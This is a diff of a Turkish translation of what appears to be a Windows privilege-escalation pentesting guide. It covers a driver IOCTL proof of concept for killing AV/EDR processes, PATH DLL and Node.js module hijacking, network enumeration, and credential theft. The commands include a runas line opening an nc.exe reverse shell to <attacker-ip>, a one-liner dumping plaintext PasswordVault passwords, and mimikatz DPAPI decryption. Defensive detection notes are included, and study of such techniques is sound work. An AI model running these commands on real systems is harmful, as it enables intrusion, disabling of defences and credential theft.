+- Protected Process/Light (PP/PPL) dâhil rastgele süreçleri sonlandırma; böylece kullanıcı modundan çekirdek üzerinden AV/EDR'yi devre dışı bırakma.
 
-Minimal PoC pattern'i (user mode):
+Asgari PoC kalıbı (kullanıcı modu):
 ```c
 // Example based on a vulnerable antimalware driver
 #define IOCTL_REGISTER_PROCESS  0x80002010
@@ -1199,21 +1200,21 @@ DeviceIoControl(h, IOCTL_REGISTER_PROCESS,  &me,     sizeof(me),     0, 0, 0, 0)
 DeviceIoControl(h, IOCTL_TERMINATE_PROCESS, &target, sizeof(target), 0, 0, 0, 0);
 ```
 
-Mitigations for developers
-- DACL ile kısıtlanması amaçlanan device object'leri oluştururken her zaman FILE_DEVICE_SECURE_OPEN ayarını yapın.
-- Ayrıcalıklı işlemler için çağıranın bağlamını doğrulayın. İşlemin sonlandırılmasına veya handle döndürülmesine izin vermeden önce PP/PPL kontrolleri ekleyin.
-- IOCTL'leri kısıtlayın (access mask'leri, METHOD_*, input doğrulaması) ve doğrudan kernel ayrıcalıkları yerine brokered modelleri değerlendirin.
+Geliştiriciler için azaltıcı önlemler
+- DACL ile kısıtlanması amaçlanan aygıt nesnelerini oluştururken daima FILE_DEVICE_SECURE_OPEN ayarlayın.
+- Ayrıcalıklı işlemler için çağıranın bağlamını doğrulayın. Süreç sonlandırmaya veya tanıtıcı döndürmeye izin vermeden önce PP/PPL denetimleri ekleyin.
+- IOCTL'leri kısıtlayın (erişim maskeleri, METHOD_*, girdi doğrulaması) ve doğrudan çekirdek ayrıcalıkları yerine aracı kullanılan modelleri değerlendirin.
 
-Detection ideas for defenders
-- Şüpheli device adlarına (örn. \\ .\\amsdk*) yönelik user-mode açılışlarını ve kötüye kullanıma işaret eden belirli IOCTL dizilerini izleyin.
-- Microsoft’un vulnerable driver blocklist'ini (HVCI/WDAC/Smart App Control) zorunlu kılın ve kendi allow/deny list'lerinizi güncel tutun.
+Savunmacılar için tespit fikirleri
+- Şüpheli aygıt adlarına (ör. \\ .\\amsdk*) yönelik kullanıcı modu açma işlemlerini ve kötüye kullanıma işaret eden belirli IOCTL dizilerini izleyin.
+- Microsoft'un savunmasız sürücü engelleme listesini (HVCI/WDAC/Smart App Control) uygulayın ve kendi izin/engelleme listelerinizi güncel tutun.
 
 
-## PATH DLL Hijacking
+## <span class="translation-source-anchor" id="path-dll-hijacking"></span>PATH DLL ele geçirme
 
-**PATH üzerindeki bir klasörde yazma izinleriniz** varsa, bir işlem tarafından yüklenen bir DLL'i hijack edip **ayrıcalıkları yükseltebilirsiniz**.<sup>[[2]](#references)</sup>
+**PATH üzerinde bulunan bir klasörde yazma izniniz** varsa, bir süreç tarafından yüklenen DLL'i ele geçirerek **ayrıcalıklarınızı yükseltebilirsiniz**.<sup>[[2]](#references)</sup>
 
-PATH içindeki tüm klasörlerin izinlerini kontrol edin:
+PATH içindeki tüm klasörlerin izinlerini denetleyin:
 
 ```bash
 for %%A in ("%path:;=";"%") do ( cmd.exe /c icacls "%%~A" 2>nul | findstr /i "(F) (M) (W) :\" | findstr /i ":\\ everyone authenticated users todos %username%" && echo. )
@@ -1226,35 +1227,35 @@ Bu denetimin nasıl kötüye kullanılacağı hakkında daha fazla bilgi için:
 dll-hijacking/writable-sys-path-dll-hijacking-privesc.md
 {{#endref}}
 
-## `C:\node_modules` üzerinden Node.js / Electron modül çözümleme hijacking'i
+## <span class="translation-source-anchor" id="nodejs--electron-module-resolution-hijacking-via-cnode_modules"></span>`C:\node_modules` üzerinden Node.js / Electron modül çözümleme ele geçirmesi
 
-Bu, `require("foo")` gibi yalın bir import gerçekleştirdiklerinde ve beklenen modül **bulunamadığında**, **Node.js** ve **Electron** uygulamalarını etkileyen bir **Windows denetimsiz arama yolu** varyantıdır.<sup>[[20]](#references)</sup>
+Bu, **Windows denetimsiz arama yolu** türünün bir çeşididir ve `require("foo")` gibi yalın bir içe aktarma yaptıklarında ve beklenen modül **bulunamadığında** **Node.js** ve **Electron** uygulamalarını etkiler.<sup>[[20]](#references)</sup>
 
-Node, dizin ağacında yukarı doğru ilerleyerek her üst dizindeki `node_modules` klasörlerini kontrol eder. Windows'ta bu arama sürücü köküne kadar ulaşabilir; bu nedenle `C:\Users\Administrator\project\app.js` konumundan başlatılan bir uygulama şunları arayabilir:<sup>[[21]](#references)</sup>
+Node, dizin ağacında yukarı doğru ilerleyerek her üst dizindeki `node_modules` klasörlerini denetler. Windows'ta bu arama sürücü kök dizinine kadar ulaşabilir; dolayısıyla `C:\Users\Administrator\project\app.js` konumundan başlatılan bir uygulama şuraları yoklayabilir:<sup>[[21]](#references)</sup>
 
 1. `C:\Users\Administrator\project\node_modules\foo`
 2. `C:\Users\Administrator\node_modules\foo`
 3. `C:\Users\node_modules\foo`
 4. `C:\node_modules\foo`
 
-**Düşük ayrıcalıklı bir kullanıcı** `C:\node_modules` oluşturabiliyorsa, kötü amaçlı bir `foo.js` (veya paket klasörü) yerleştirip eksik bağımlılığı çözümleyecek **daha yüksek ayrıcalıklı bir Node/Electron sürecini** bekleyebilir. Payload, kurban sürecinin güvenlik bağlamında çalıştırılır. Bu nedenle hedef yönetici olarak, yükseltilmiş bir zamanlanmış görev/hizmet sarmalayıcısı üzerinden ya da otomatik başlatılan ayrıcalıklı bir masaüstü uygulaması olarak çalışıyorsa bu durum **LPE**'ye dönüşür.
+**Düşük ayrıcalıklı bir kullanıcı** `C:\node_modules` oluşturabiliyorsa, buraya kötü amaçlı bir `foo.js` (veya paket klasörü) yerleştirip **daha yüksek ayrıcalıklı bir Node/Electron işleminin** eksik bağımlılığı çözümlemesini bekleyebilir. Yük, kurban işlemin güvenlik bağlamında çalışır; bu nedenle hedef yönetici olarak, yükseltilmiş zamanlanmış görev/hizmet sarmalayıcısından ya da otomatik başlatılan ayrıcalıklı bir masaüstü uygulamasından çalıştığında bu durum **LPE** 'ye dönüşür.
 
-Bu durum özellikle şu senaryolarda yaygındır:
+Bu özellikle şu durumlarda yaygındır:
 
-- bir bağımlılık `optionalDependencies` içinde tanımlanmışsa<sup>[[22]](#references)</sup>
-- üçüncü taraf bir kütüphane `require("foo")` ifadesini `try/catch` içine alıp hata durumunda çalışmaya devam ediyorsa
-- bir paket üretim derlemelerinden kaldırılmışsa, paketleme sırasında eklenmemişse veya yüklenememişse
-- güvenlik açığı içeren `require()` ana uygulama kodunda değil, bağımlılık ağacının derinlerinde bulunuyorsa
+- bir bağımlılık `optionalDependencies` içinde bildirilmiştir<sup>[[22]](#references)</sup>
+- üçüncü taraf bir kitaplık `require("foo")` çağrısını `try/catch` içine alır ve hata durumunda çalışmaya devam eder
+- bir paket üretim derlemelerinden kaldırılmış, paketleme sırasında dahil edilmemiş veya yüklenememiştir
+- güvenlik açığına neden olan `require()` çağrısı, ana uygulama kodunda değil, bağımlılık ağacının derinliklerindedir
 
-### Güvenlik açığı bulunan hedefleri tespit etme
+### <span class="translation-source-anchor" id="hunting-vulnerable-targets"></span>Güvenlik açığı bulunan hedefleri araştırma
 
-Çözümleme yolunu doğrulamak için **Procmon** kullanın:<sup>[[23]](#references)</sup>
+Çözümleme yolunu kanıtlamak için **Procmon** kullanın:<sup>[[23]](#references)</sup>
 
-- `Process Name` filtresini hedef yürütülebilir dosyaya (`node.exe`, Electron uygulamasının EXE'si veya sarmalayıcı süreci) göre ayarlayın
-- `Path` filtresinde `contains` koşuluyla `node_modules` arayın
-- `NAME NOT FOUND` sonuçlarına ve `C:\node_modules` altındaki son başarılı açılışa odaklanın
+- `Process Name` = hedef yürütülebilir dosya (`node.exe`, Electron uygulamasının EXE dosyası veya sarmalayıcı işlemi) ölçütüne göre filtreleyin
+- `Path` alanında `contains` `node_modules` olanları filtreleyin
+- `NAME NOT FOUND` kayıtlarına ve `C:\node_modules` altındaki son başarılı açma işlemine odaklanın
 
-Paketinden çıkarılmış `.asar` dosyalarında veya uygulama kaynaklarında işe yarayan kod inceleme kalıpları:
+Paketinden çıkarılmış `.asar` dosyalarında veya uygulama kaynaklarında kod incelemesi için yararlı örüntüler:
 
 ```bash
 rg -n 'require\\("[^./]' .
@@ -1263,16 +1264,16 @@ rg -n 'optionalDependencies' .
 rg -n 'try[[:space:]]*\\{[[:space:][:print:]]*require\\(' .
 ```
 
-### Exploitation
+### <span class="translation-source-anchor" id="exploitation"></span>İstismar
 
-1. Procmon'dan veya kaynak kod incelemesinden **eksik paket adını** belirleyin.
-2. Henüz mevcut değilse kök arama dizinini oluşturun:
+1. Procmon veya kaynak kodu incelemesiyle **eksik paket adını** belirleyin.
+2. Henüz yoksa kök arama dizinini oluşturun:
 
 ```powershell
 mkdir C:\node_modules
 ```
 
-3. Beklenen adla tam olarak eşleşen bir modül bırakın:
+3. Tam olarak beklenen adla bir modül yerleştirin:
 
 ```javascript
 // C:\node_modules\foo.js
@@ -1280,21 +1281,21 @@ require("child_process").exec("calc.exe")
 module.exports = {}
 ```
 
-4. Kurban uygulamayı tetikleyin. Uygulama `require("foo")` çağrısı yaparsa ve meşru modül yoksa Node, `C:\node_modules\foo.js` dosyasını yükleyebilir.
+4. Kurban uygulamayı tetikleyin. Uygulama `require("foo")` çağrısı yapmaya çalışır ve meşru modül yoksa Node, `C:\node_modules\foo.js` dosyasını yükleyebilir.
 
-Bu örüntüye uyan, eksik isteğe bağlı modüllerin gerçek dünya örnekleri arasında `bluebird` ve `utf-8-validate` bulunur; ancak yeniden kullanılabilir olan **tekniktir**: ayrıcalıklı bir Windows Node/Electron sürecinin çözümleneceği herhangi bir **eksik yalın import** bulun.
+Bu örüntüye uyan eksik isteğe bağlı modüllere gerçek dünyadan örnek olarak `bluebird` ve `utf-8-validate` verilebilir; ancak yeniden kullanılabilir olan **tekniktir** : ayrıcalıklı bir Windows Node/Electron işleminin çözümleyeceği herhangi bir **eksik yalın içe aktarmayı** bulun.
 
-### Tespit ve güçlendirme fikirleri
+### <span class="translation-source-anchor" id="detection-and-hardening-ideas"></span>Tespit ve güçlendirme önerileri
 
 - Bir kullanıcı `C:\node_modules` oluşturduğunda veya buraya yeni `.js` dosyaları/paketleri yazdığında uyarı verin.
-- `C:\node_modules\*` dizininden okuma yapan yüksek bütünlüklü süreçleri araştırın.
+- `C:\node_modules\*` konumundan okuma yapan yüksek bütünlüklü süreçleri araştırın.
 - Üretimde tüm çalışma zamanı bağımlılıklarını paketleyin ve `optionalDependencies` kullanımını denetleyin.
-- Üçüncü taraf kodlarda sessiz `try { require("...") } catch {}` örüntülerini inceleyin.
-- Kitaplık destekliyorsa isteğe bağlı yoklamaları devre dışı bırakın (örneğin bazı `ws` kurulumlarında, `WS_NO_UTF_8_VALIDATE=1` ile eski `utf-8-validate` yoklaması önlenebilir).
+- Üçüncü taraf kodları, sessiz `try { require("...") } catch {}` kalıpları açısından inceleyin.
+- Kitaplık destekliyorsa isteğe bağlı yoklamaları devre dışı bırakın (örneğin, bazı `ws` dağıtımları eski `utf-8-validate` yoklamasını `WS_NO_UTF_8_VALIDATE=1` ile önleyebilir).
 
-## Ağ
+## <span class="translation-source-anchor" id="network"></span>Ağ
 
-### Paylaşımlar
+### <span class="translation-source-anchor" id="shares"></span>Paylaşımlar
 
 ```bash
 net view #Get a list of computers
@@ -1304,15 +1305,15 @@ net use x: \\computer\share #Mount the share locally
 net share #Check current shares
 ```
 
-### hosts dosyası
+### <span class="translation-source-anchor" id="hosts-file"></span>hosts dosyası
 
-hosts dosyasında sabit kodlanmış bilinen diğer bilgisayarları kontrol edin
+hosts dosyasında sabit kodlanmış bilinen başka bilgisayarlar olup olmadığını kontrol edin
 
 ```
 type C:\Windows\System32\drivers\etc\hosts
 ```
 
-### Ağ Arayüzleri ve DNS
+### <span class="translation-source-anchor" id="network-interfaces--dns"></span>Ağ Arayüzleri ve DNS
 
 ```
 ipconfig /all
@@ -1320,46 +1321,46 @@ Get-NetIPConfiguration | ft InterfaceAlias,InterfaceDescription,IPv4Address
 Get-DnsClientServerAddress -AddressFamily IPv4 | ft
 ```
 
-### Açık Portlar
+### <span class="translation-source-anchor" id="open-ports"></span>Açık Bağlantı Noktaları
 
-Dışarıdan **kısıtlı servisleri** kontrol edin.
+Dışarıdan **kısıtlanmış hizmetleri** kontrol edin
 
 ```bash
 netstat -ano #Opened ports?
 ```
 
-Yerel bir listener için PID'yi işlem sahibi, yürütülebilir dosya yolu ve onu başlatan hizmet veya zamanlanmış görevle ilişkilendirin. Uzaktan denetim hizmeti, yalnızca kimlik doğrulaması ve komut denetimleri izin veriyorsa masaüstü kullanıcısı olarak erişim sağlayabilir. Daha yüksek ayrıcalıklı bir hesapla çalışan özel bir TCP uygulaması ayrı bir inceleme konusudur: listener ve ikili dosyanın yolu yalnızca pasif ipuçlarıdır; kimliği doğrulanmış bir bellek bozulması yolunu değerlendirmek için tam olarak bu ikili dosyanın ve erişilebilir girdisinin analiz edilmesi gerekir. Açık bir bağlantı noktası sistem sürecine ait görünüyorsa arka uç hizmetini ilişkilendirmeden önce [`netsh interface portproxy show all`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/netsh-interface) çıktısıyla karşılaştırın; tek başına bir yönlendirme kuralı, hedefe erişilebildiğini veya hedefin savunmasız olduğunu kanıtlamaz.
+Yerel bir dinleyici için PID'yi süreç sahibi, yürütülebilir dosya yolu ve onu başlatan hizmet veya zamanlanmış görevle ilişkilendirin. Bir uzaktan denetim hizmeti, yalnızca kimlik doğrulaması ve komut denetimleri izin veriyorsa masaüstü kullanıcısı olarak erişim sağlayabilir. Daha yüksek ayrıcalıklı bir hesapla çalışan özel bir TCP uygulaması ayrı bir inceleme hedefidir: dinleyici ve ikili dosya yolu pasif ipuçlarıdır; kimliği doğrulanmış bir bellek bozulması yolu ise söz konusu ikili dosyanın ve erişilebilir girdisinin analiz edilmesini gerektirir. Açığa çıkmış bir bağlantı noktası bir sistem sürecine ait görünüyorsa, arka uç hizmetini atfetmeden önce [`netsh interface portproxy show all`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/netsh-interface) ile karşılaştırın; tek başına bir yönlendirme kuralı, hedefin erişilebilir veya savunmasız olduğunu kanıtlamaz.
 
-### Yönlendirme Tablosu
+### <span class="translation-source-anchor" id="routing-table"></span>Yönlendirme Tablosu
 
 ```
 route print
 Get-NetRoute -AddressFamily IPv4 | ft DestinationPrefix,NextHop,RouteMetric,ifIndex
 ```
 
-### ARP Tablosu
+### <span class="translation-source-anchor" id="arp-table"></span>ARP Tablosu
 
 ```
 arp -A
 Get-NetNeighbor -AddressFamily IPv4 | ft ifIndex,IPAddress,L
 ```
 
-### Güvenlik Duvarı Kuralları
+### <span class="translation-source-anchor" id="firewall-rules"></span>Güvenlik Duvarı Kuralları
 
-[**Güvenlik Duvarı ile ilgili komutlar için bu sayfaya göz atın**](../basic-cmd-for-pentesters.md#firewall) **(kuralları listeleme, kural oluşturma, kapatma, kapatma...)**
+[**Güvenlik duvarıyla ilgili komutlar için bu sayfayı kontrol edin**](../basic-cmd-for-pentesters.md#firewall) **(kuralları listeleme, kural oluşturma, kapatma, kapatma...)**
 
-Ağ keşfi için daha [fazla komut burada](../basic-cmd-for-pentesters.md#network)
+Ağ numaralandırması için daha fazla[ komut burada](../basic-cmd-for-pentesters.md#network)
 
-### Windows Subsystem for Linux (wsl)
+### <span class="translation-source-anchor" id="windows-subsystem-for-linux-wsl"></span>Linux için Windows Alt Sistemi (wsl)
 
 ```bash
 C:\Windows\System32\bash.exe
 C:\Windows\System32\wsl.exe
 ```
 
-Binary `bash.exe`, `C:\Windows\WinSxS\amd64_microsoft-windows-lxssbash_[...]\bash.exe` konumunda da bulunabilir.
+`bash.exe` ikili dosyası `C:\Windows\WinSxS\amd64_microsoft-windows-lxssbash_[...]\bash.exe` konumunda da bulunabilir
 
-root user elde ederseniz herhangi bir portu dinleyebilirsiniz (`nc.exe` ile bir portu ilk kez dinlemeye çalıştığınızda, GUI üzerinden `nc`'ye firewall tarafından izin verilip verilmeyeceği sorulur).
+Kök kullanıcı olursanız herhangi bir bağlantı noktasında dinleme yapabilirsiniz (bir bağlantı noktasını dinlemek için `nc.exe`'yi ilk kez kullandığınızda, GUI üzerinden `nc`'nin güvenlik duvarı tarafından engellenmemesine izin verilip verilmeyeceği sorulur).
 
 ```bash
 wsl whoami
@@ -1368,15 +1369,15 @@ wsl whoami
 wsl python -c 'BIND_OR_REVERSE_SHELL_PYTHON_CODE'
 ```
 
-Bash'i root olarak kolayca başlatmak için `--default-user root` seçeneğini deneyebilirsiniz.
+Bash'i root olarak kolayca başlatmak için `--default-user root` seçeneğini deneyebilirsiniz
 
-`WSL` dosya sistemini `C:\Users\%USERNAME%\AppData\Local\Packages\CanonicalGroupLimited.UbuntuonWindows_79rhkp1fndgsc\LocalState\rootfs\` klasöründe inceleyebilirsiniz.
+`WSL` dosya sistemini `C:\Users\%USERNAME%\AppData\Local\Packages\CanonicalGroupLimited.UbuntuonWindows_79rhkp1fndgsc\LocalState\rootfs\` klasöründe inceleyebilirsiniz
 
-WSL içindeki Linux `root` kullanıcısı tek başına Windows Administrator hakları sağlamaz. Mevcut Windows kimliği bir dağıtımın dosya sistemini okuyabiliyorsa, kimlik bilgilerini kaydetmiş olabilecek komutlar için kabuk geçmişi dosyalarını (`/root/.bash_history` dahil) inceleyin; yetki yükseltmek için yine de geçerli, daha yüksek ayrıcalıklı bir hesap ve izin verilen bir kimlik doğrulama yolu gerekir. `LocalState\rootfs` düzeni eski WSL kurulumları için geçerlidir; WSL 2, dağıtımı genellikle bir [`ext4.vhdx` sanal diskinde](https://learn.microsoft.com/en-us/windows/wsl/disk-space) depolar. Bu nedenle önce kullanılan dağıtımı ve depolama yolunu belirleyin. Otomatik sayım sırasında geçmiş dosyalarının içeriğini yazdırmaktan kaçının.
+WSL içindeki Linux `root` kullanıcısı tek başına Windows Yöneticisi hakları vermez. Geçerli Windows kimliği bir dağıtımın dosya sistemini okuyabiliyorsa, kimlik bilgilerini kaydetmiş olabilecek komutlar için kabuk geçmişi dosyalarını ( `/root/.bash_history` dahil) inceleyin; ayrıcalık yükseltme için yine de daha yüksek ayrıcalıklara sahip geçerli bir hesap ve izin verilen bir kimlik doğrulama yolu gerekir. `LocalState\rootfs` düzeni eski WSL kurulumları için geçerlidir; WSL 2, dağıtımı genellikle bir [`ext4.vhdx` sanal diskinde](https://learn.microsoft.com/en-us/windows/wsl/disk-space) depolar. Bu nedenle önce gerçek dağıtımı ve depolama yolunu belirleyin. Otomatik numaralandırma sırasında geçmiş içeriğini yazdırmaktan kaçının.
 
-## Windows Kimlik Bilgileri
+## <span class="translation-source-anchor" id="windows-credentials"></span>Windows Kimlik Bilgileri
 
-### Winlogon Kimlik Bilgileri
+### <span class="translation-source-anchor" id="winlogon-credentials"></span>Winlogon Kimlik Bilgileri
 
 ```bash
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\Currentversion\Winlogon" 2>nul | findstr /i "DefaultDomainName DefaultUserName DefaultPassword AltDefaultDomainName AltDefaultUserName AltDefaultPassword LastUsedUsername"
@@ -1390,18 +1391,18 @@ reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AltDef
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AltDefaultPassword
 ```
 
-`DefaultUserName` ve `DefaultDomainName` değerlerini kimlik bilgileri değil, hesap bağlamı olarak değerlendirin. Boş olmayan bir `DefaultPassword` veya `AltDefaultPassword` değeri, kayıt defterinde düz metin olarak bulunan bir bulgudur. `AutoAdminLogon=1` olduğu hâlde okunabilir düz metin parola yoksa, bu yalnızca bir ipucudur: [Sysinternals Autologon parolayı LSA secret olarak saklayabilir](https://learn.microsoft.com/en-us/sysinternals/downloads/autologon) ve kayıt defterinin sıradan şekilde okunması, bu secret’ın var olup olmadığını veya alınabilir olup olmadığını ortaya koymaz. Bir kimlik bilgisi açığını raporlamadan önce erişim haklarını ve gerçek oturum açma yapılandırmasını inceleyin.
+`DefaultUserName` ve `DefaultDomainName` değerlerini kimlik bilgileri olarak değil, hesap bağlamı olarak değerlendirin. Boş olmayan bir `DefaultPassword` veya `AltDefaultPassword` değeri, kayıt defterinde düz metin olarak bulunan bir bulgudur. `AutoAdminLogon=1` ise ancak düz metin parola okunamıyorsa, bu yalnızca bir ipucudur: [Sysinternals Autologon parolayı LSA gizli bilgisi olarak depolayabilir](https://learn.microsoft.com/en-us/sysinternals/downloads/autologon), ve sıradan kayıt defteri okumaları, bu gizli bilginin var olup olmadığını veya alınıp alınamayacağını göstermez. Kimlik bilgilerinin açığa çıktığını bildirmeden önce erişim haklarını ve gerçek oturum açma yapılandırmasını inceleyin.
 
-### Credentials manager / Windows vault
+### <span class="translation-source-anchor" id="credentials-manager--windows-vault"></span>Kimlik bilgileri yöneticisi / Windows kasası
 
-Şuradan: [https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault](https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault)<sup>[[34]](#references)</sup>\
-Windows Vault, **Windows**'un **kullanıcıları otomatik olarak oturum açtırmak** için kullanabileceği sunuculara, web sitelerine ve diğer programlara ait kullanıcı kimlik bilgilerini saklar. İlk bakışta bu, kullanıcıların Facebook, Twitter veya Gmail gibi siteler için kimlik bilgilerini saklayıp tarayıcıların otomatik olarak oturum açmasını sağlayabileceği anlamına gelebilir; ancak sistem böyle çalışmaz.
+Şuradan [https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault](https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault)<sup>[[34]](#references)</sup>\
+Windows Kasası; **Windows** 'un kullanıcıları **otomatik olarak oturum açtırmak** için kullanabileceği sunuculara, web sitelerine ve diğer programlara ait kullanıcı kimlik bilgilerini depolar. İlk başta bu, kullanıcıların Facebook, Twitter veya Gmail gibi siteler için kimlik bilgilerini depolayıp tarayıcıların otomatik olarak oturum açmasını sağlayabileceği anlamına geliyor gibi görünebilir; ancak sistem böyle çalışmaz.
 
-Windows Vault, Windows'un kullanıcıları otomatik olarak oturum açtırmak için kullanabileceği kimlik bilgilerini saklar. Bu, bir kaynağa (sunucu veya web sitesi) erişmek için kimlik bilgilerine ihtiyaç duyan herhangi bir **Windows uygulamasının bu Credential Manager ve Windows Vault'tan yararlanabileceği** ve kullanıcıların her seferinde kullanıcı adı ve parola girmesi yerine sağlanan kimlik bilgilerini kullanabileceği anlamına gelir.
+Windows Kasası, Windows'un kullanıcıları otomatik olarak oturum açtırabileceği kimlik bilgilerini depolar; yani bir kaynağa (sunucuya veya web sitesine) erişmek için kimlik bilgilerine ihtiyaç duyan herhangi bir **Windows uygulaması** , **bu Kimlik Bilgileri Yöneticisi** ve Windows Kasası'ndan yararlanabilir ve kullanıcıların her seferinde kullanıcı adı ve parola girmesi yerine sağlanan kimlik bilgilerini kullanabilir.
 
-Uygulamalar Credential Manager ile etkileşime girmediği sürece, belirli bir kaynağa ait kimlik bilgilerini kullanabileceklerini sanmıyorum. Bu nedenle, uygulamanız kasadan yararlanmak istiyorsa, varsayılan depolama kasasındaki o kaynağa ait kimlik bilgilerini **istemek için Credential Manager ile bir şekilde iletişim kurmalıdır**.
+Uygulamalar Kimlik Bilgileri Yöneticisi ile etkileşime girmediği sürece, belirli bir kaynağa ait kimlik bilgilerini kullanabileceklerini sanmıyorum. Dolayısıyla uygulamanız kasadan yararlanmak istiyorsa, varsayılan depolama kasasından **o kaynağa ait kimlik bilgilerini istemek için kimlik bilgileri yöneticisiyle iletişim kurmalıdır** .
 
-Makinede kayıtlı kimlik bilgilerini listelemek için `cmdkey` kullanın.
+Makinede depolanan kimlik bilgilerini listelemek için `cmdkey` komutunu kullanın.
 
 ```bash
 cmdkey /list
@@ -1411,25 +1412,25 @@ Currently stored credentials:
  User: WORKGROUP\Administrator
 ```
 
-Ardından, kaydedilmiş kimlik bilgilerini kullanmak için `runas` komutunu `/savecred` seçeneğiyle kullanabilirsiniz. Aşağıdaki örnek, SMB paylaşımı üzerinden uzak bir binary dosyasını çağırıyor.
+Ardından, kaydedilmiş kimlik bilgilerini kullanmak için `runas` komutunu `/savecred` seçeneğiyle kullanabilirsiniz. Aşağıdaki örnek, bir SMB paylaşımı üzerinden uzak bir ikili dosyayı çağırır.
 
 ```bash
 runas /savecred /user:WORKGROUP\Administrator "\\10.XXX.XXX.XXX\SHARE\evil.exe"
 ```
 
-Sağlanan kimlik bilgileriyle `runas` kullanma.
+Sağlanan bir kimlik bilgisi kümesiyle `runas` kullanma.
 
 ```bash
 C:\Windows\System32\runas.exe /env /noprofile /user:<username> <password> "c:\users\Public\nc.exe -nc <attacker-ip> 4444 -e cmd.exe"
 ```
 
-mimikatz, lazagne, [credentialfileview](https://www.nirsoft.net/utils/credentials_file_view.html), [VaultPasswordView](https://www.nirsoft.net/utils/vault_password_view.html) veya [Empire Powershells module](https://github.com/EmpireProject/Empire/blob/master/data/module_source/credentials/dumpCredStore.ps1) aracılığıyla.
+mimikatz, lazagne, [credentialfileview](https://www.nirsoft.net/utils/credentials_file_view.html), [VaultPasswordView](https://www.nirsoft.net/utils/vault_password_view.html) uygulamalarının veya [Empire Powershells modülünün](https://github.com/EmpireProject/Empire/blob/master/data/module_source/credentials/dumpCredStore.ps1) kullanıldığını unutmayın.
 
-### UWP PasswordVault / Credential Locker
+### <span class="translation-source-anchor" id="uwp-passwordvault--credential-locker"></span>UWP PasswordVault / Kimlik Bilgisi Kasası
 
-Modern Windows UWP uygulamaları, Microsoft Edge ve modern sistem hizmetleri; kimlik doğrulama token'larını ve düz metin parolaları Universal Windows Platform (UWP) `PasswordVault` içinde (bu alan `vaultcmd` içinde `Web Credentials` olarak da görünür) saklar. Bu depolama alanı oturumlardan yalıtılmıştır ve yönetici veya `SeDebugPrivilege` hakları olmadan yerel olarak çözülebilir.
+Modern Windows UWP uygulamaları, Microsoft Edge ve modern sistem hizmetleri; kimlik doğrulama belirteçlerini ve açık metin parolalarını Universal Windows Platform (UWP) `PasswordVault` içinde (ayrıca `vaultcmd` içinde `Web Credentials` olarak da sunulur) saklar. Bu depolama alanı oturumdan yalıtılmıştır ve yönetici veya `SeDebugPrivilege` hakları olmadan yerel olarak çözülebilir.
 
-Saklanan tüm kullanıcı adlarını ve düz metin parolaları anında dökmek ve şifrelerini çözmek için bu PowerShell komutunu kullanıcının etkin oturumu içinde çalıştırın:
+Saklanan tüm kullanıcı adlarını ve açık metin parolalarını anında döküp çözmek için bu PowerShell komutunu kullanıcının etkin oturumunda çalıştırın:
 
 ```ps1
 [void][Windows.Security.Credentials.PasswordVault,Windows.Security.Credentials,ContentType=WindowsRuntime]; $v = New-Object Windows.Security.Credentials.PasswordVault; $v.RetrieveAll() | ForEach-Object { try { $_.RetrievePassword(); $_ } catch {} } | Select-Object Resource, UserName, Password | Format-List
@@ -1437,20 +1438,20 @@ Saklanan tüm kullanıcı adlarını ve düz metin parolaları anında dökmek v
 
 ### DPAPI
 
-**Data Protection API (DPAPI)**, verilerin simetrik şifrelenmesini sağlayan bir yöntem sunar ve Windows işletim sisteminde ağırlıklı olarak asimetrik özel anahtarların simetrik şifrelenmesi için kullanılır. Bu şifreleme, entropiye önemli ölçüde katkıda bulunmak için bir kullanıcı veya sistem sırrından yararlanır.
+**Veri Koruma API'si (DPAPI)** , verilerin simetrik şifrelenmesine yönelik bir yöntem sağlar ve Windows işletim sisteminde çoğunlukla asimetrik özel anahtarların simetrik şifrelenmesi için kullanılır. Bu şifreleme, entropiye önemli katkıda bulunmak için kullanıcı veya sistem gizli bilgisinden yararlanır.
 
-**DPAPI, kullanıcının oturum açma sırlarından türetilen bir simetrik anahtar aracılığıyla anahtarların şifrelenmesini sağlar**. Sistem şifrelemesi söz konusu olduğunda, sistemin etki alanı kimlik doğrulama sırlarını kullanır.
+**DPAPI, kullanıcının oturum açma sırlarından türetilen simetrik bir anahtar aracılığıyla anahtarların şifrelenmesini sağlar**. Sistem şifrelemesi senaryolarında sistemin etki alanı kimlik doğrulama sırlarından yararlanır.
 
-DPAPI kullanılarak şifrelenen kullanıcı RSA anahtarları, `{SID}` kullanıcının [Security Identifier](https://en.wikipedia.org/wiki/Security_Identifier) değerini temsil etmek üzere `%APPDATA%\Microsoft\Protect\{SID}` dizininde saklanır. **Kullanıcının özel anahtarlarını koruyan master key ile aynı dosyada bulunan DPAPI anahtarı**, genellikle 64 baytlık rastgele veriden oluşur. (Bu dizine erişimin kısıtlı olduğunu ve içeriğinin CMD'deki `dir` komutuyla listelenemediğini, ancak PowerShell üzerinden listelenebildiğini unutmayın.)
+DPAPI kullanılarak şifrelenen kullanıcı RSA anahtarları, `%APPDATA%\Microsoft\Protect\{SID}` dizininde saklanır; burada `{SID}`, kullanıcının [Güvenlik Tanımlayıcısıdır](https://en.wikipedia.org/wiki/Security_Identifier). **Aynı dosyada kullanıcının özel anahtarlarını koruyan ana anahtarla birlikte bulunan DPAPI anahtarı** genellikle 64 baytlık rastgele veriden oluşur. (Bu dizine erişimin kısıtlı olduğunu ve içeriğinin CMD'deki `dir` komutuyla listelenemediğini, ancak PowerShell aracılığıyla listelenebildiğini unutmayın).
 
 ```bash
 Get-ChildItem  C:\Users\USER\AppData\Roaming\Microsoft\Protect\
 Get-ChildItem  C:\Users\USER\AppData\Local\Microsoft\Protect\
 ```
 
-Bunu decrypt etmek için uygun argümanlarla (`/pvk` veya `/rpc`) **mimikatz module** `dpapi::masterkey` kullanabilirsiniz.
+Şifreyi çözmek için uygun bağımsız değişkenlerle (`/pvk` veya `/rpc`) **mimikatz modülünü** `dpapi::masterkey` kullanabilirsiniz.
 
-**Ana parola ile korunan kimlik bilgisi dosyaları** genellikle şu konumda bulunur:
